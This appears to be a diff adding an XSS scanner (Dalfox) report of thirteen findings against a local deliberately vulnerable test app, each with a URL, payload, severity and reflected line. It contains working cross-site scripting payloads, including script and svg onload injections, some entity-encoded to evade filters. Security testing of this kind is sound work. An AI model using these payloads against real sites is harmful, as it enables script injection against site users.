@@ -1,0 +1,120 @@
+Dalfox
+==================================================
+
+ #1
+: V
+URL: http://localhost:9090/xss/dom/domwrite?in=%3Balert%281%29%3B
+: 
+Payload: 
+: High
+: 
+--------------------------------------------------
+
+ #2
+: V
+URL: http://localhost:9090/xss/dom/domwrite?in=%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%601%60%3E
+: 
+Payload: 
+: High
+: 
+--------------------------------------------------
+
+ #3
+: R
+URL: http://localhost:9090/xss/reflect/full1?in=change_me%22%3Easd
+: in
+Payload: ">asd
+: Medium
+: 6 line:  &quot; is: change_me">asd
+--------------------------------------------------
+
+ #4
+: R
+URL: http://localhost:9090/xss/reflect/full1?in=change_me%27%3Easd
+: in
+Payload: '>asd
+: Medium
+: 6 line:  &quot; is: change_me'>asd
+--------------------------------------------------
+
+ #5
+: V
+URL: http://localhost:9090/xss/reflect/full1?in=change_me%3C%2Fscript%3E%3Csvg%3E%3Cscript%2Fclass%3Ddalfox%3Ealert%281%29%3C%2Fscript%3E-%2526apos%3B
+: in
+Payload: </script><svg><script/class=dalfox>alert(1)</script>-%26apos;
+: High
+: 6 line:  &quot; is: change_me</script><svg><script/class=dalfox>alert(1)</script>-%26apos
+--------------------------------------------------
+
+ #6
+: R
+URL: http://localhost:9090/xss/reflect/enc2?in=enc2%27%3Easd
+: in
+Payload: '>asd
+: Medium
+: 6 line:  var f = "enc2'>asd";
+--------------------------------------------------
+
+ #7
+: R
+URL: http://localhost:9090/xss/reflect/enc2?in=enc2%22%3Easd
+: in
+Payload: ">asd
+: Medium
+: 6 line:  var f = "enc2\">asd";
+--------------------------------------------------
+
+ #8
+: R
+URL: http://localhost:9090/xss/reflect/onmouseover?in=changeme4%22%3Easd
+: in
+Payload: ">asd
+: Medium
+: 7 line:  put value="changeme4">asd" name="in" size="40"><BR>
+--------------------------------------------------
+
+ #9
+: R
+URL: http://localhost:9090/xss/reflect/onmouseover?in=changeme4%27%3Easd
+: in
+Payload: '>asd
+: Medium
+: 7 line:  put value="changeme4'>asd" name="in" size="40"><BR>
+--------------------------------------------------
+
+ #10
+: R
+URL: http://localhost:9090/xss/reflect/onmouseover?in=changeme4%27%22%3E%3Csvg%2Fonload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
+: in
+Payload: '"><svg/onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f
+: Medium
+: 7 line:  put value="changeme4'"><svg/onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f"
+--------------------------------------------------
+
+ #11
+: V
+URL: http://localhost:9090/xss/reflect/onmouseover?in=changeme4%27%22%3E%3Csvg%2Fclass%3Ddalfox+onload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
+: in
+Payload: '"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f
+: High
+: 7 line:  put value="changeme4'"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#
+--------------------------------------------------
+
+ #12
+: V
+URL: http://localhost:9090/xss/reflect/doubq1?in=change_me2%2527%253E%253C%2573%2556%2567%252F%256F%256E%256C%256F%2561%2564%253D%2561%256C%2565%2572%2574%2528%2531%2529%2520%2569%2564%253D%2564%2561%256C%2566%256F%2578%253E
+: in
+Payload: '><sVg/onload=alert(1) id=dalfox>
+: High
+: 6 line:  quot; is: change_me2'><sVg/onload=alert(1) id=dalfox>
+--------------------------------------------------
+
+ #13
+: V
+URL: http://localhost:9090/xss/reflect/onmouseover_unquoted?in=changeme5%27%22%3E%3Csvg%2Fclass%3Ddalfox+onload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f
+: in
+Payload: '"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f
+: High
+: 
+--------------------------------------------------
+
